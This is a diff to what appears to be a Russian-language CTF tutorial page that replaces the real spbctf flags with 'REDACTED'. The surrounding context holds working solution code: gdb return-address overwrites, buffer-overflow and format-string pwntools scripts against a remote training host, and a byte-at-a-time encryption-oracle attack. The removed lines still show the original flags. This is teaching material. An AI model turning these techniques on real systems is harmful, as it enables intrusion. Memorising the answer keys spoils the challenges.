@@ -260,7 +260,7 @@ objdump -R fptr2 | grep puts                  # GOT-слоты (R_X86_64_JUMP_SL
           runnable: false,
           code: `# Задача: вызвать yes_print_the_flag. Адрес найден в nm/Ghidra: 0x4004f0 (запускать локально).
 gdb -q ./mc1 -batch \\\n  -ex "set debuginfod enabled off" \\\n  -ex "break *0x400539" -ex run \\\n  -ex "set *(unsigned long*)$rsp = 0x4004f0" \\\n  -ex "call (int)fflush(0)" \\\n  -ex "call (void)yes_print_the_flag()" \\\n  -ex "call (int)fflush(0)"
-# -> spbctf{jumpy_jump_t0_th3_n33ded_func}
+# -> spbctf{REDACTED}
 #
 # Разбор по строкам: break на ret main (0x400539) останавливает программу ДО выхода;
 # set *(unsigned long*)$rsp = ... перетирает АДРЕС ВОЗВРАТА, лежащий на верхушке
@@ -275,7 +275,7 @@ gdb -q ./mc1 -batch \\\n  -ex "set debuginfod enabled off" \\\n  -ex "break *0x4
           runnable: false,
           code: `# mc3: программа сравнивает локальную переменную с 31337 (0x7a69). Ввода нет — патчим:
 gdb -q ./mc3 -batch \\\n  -ex "break *0x400531" -ex run \\\n  -ex "set {int}($rbp-0x8) = 0x7a69" \\\n  -ex continue
-# -> spbctf{w3_g0t_s0me_31337_d00d_over_h3r3}
+# -> spbctf{REDACTED}
 # Синтаксис set {тип}(адрес) = значение — запись в память с приведением типа.
 
 # mc9: обратная задача — найти адрес инструкции, записавшей значение в 0x602984.
@@ -343,7 +343,7 @@ io.recvuntil(b"to \\'")            # единственный recv: до отк�
 secret = io.recvuntil(b"\\'")[:-1] # строка до закрывающей кавычки (кавычку срезаем)
 io.send(b"A" * 0x40 + secret)     # ОДИН send: buf@0x601070 -> string1@0x6010b0
 print(io.recvall(timeout=3))      # alarm убьёт сервис -> recvall соберёт вывод
-# -> spbctf{how_d1d_y0u_l1ke_the_g37s_func}
+# -> spbctf{REDACTED}
 
 # --- вариант 2: число (mc8) — то же, но парсим %d и упаковываем p32
 io = remote("109.233.56.90", 11588)
@@ -351,7 +351,7 @@ io.recvuntil(b"to \\'")
 n = int(io.recvuntil(b"\\'")[:-1])
 io.send(b"A" * 0x40 + p32(n))     # number1@0x6010a0: int, 4 байта little-endian
 print(io.recvall(timeout=3))
-# -> spbctf{w3lp_that_w4s_34sy_aft3r_prev1ous_1}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'callout',
@@ -418,7 +418,7 @@ io = remote("109.233.56.90", 11571)
 io.recvrepeat(2)                          # собрать баннер целиком
 io.sendline(("%.17g %d %d" % (d0, i1, u2)).encode())
 print(io.recvrepeat(3).decode(errors="replace"))
-# -> spbctf{aaf452e1eb4f815c858047d557caf5ce}`,
+# -> spbctf{REDACTED}`,
         },
         {
           type: 'sub',
@@ -440,7 +440,7 @@ def encrypt_prefix_dependent(pt, key):
     return bytes(((b ^ key[i % len(key)]) + i) & 0xFF for i, b in enumerate(pt))
 
 key = os.urandom(16)
-REAL_PT = b"spbctf{plsnoreverseusedebuggers}"
+REAL_PT = b"spbctf{REDACTED}"
 REAL_CT = encrypt_prefix_dependent(REAL_PT, key)   # "известный шифртекст задачи"
 
 known = b""
@@ -468,7 +468,7 @@ for i in range(len(REAL_CT)):
         ct = re.search(rb"hex: ([0-9a-f]+)", out).group(1)
         if bytes.fromhex(ct.decode())[i] == REAL_CT[i]:
             known += bytes([c]); break
-print(known.decode())   # -> spbctf{plsnoreverseusedebuggers}`,
+print(known.decode())   # -> spbctf{REDACTED}`,
         },
         {
           type: 'callout',
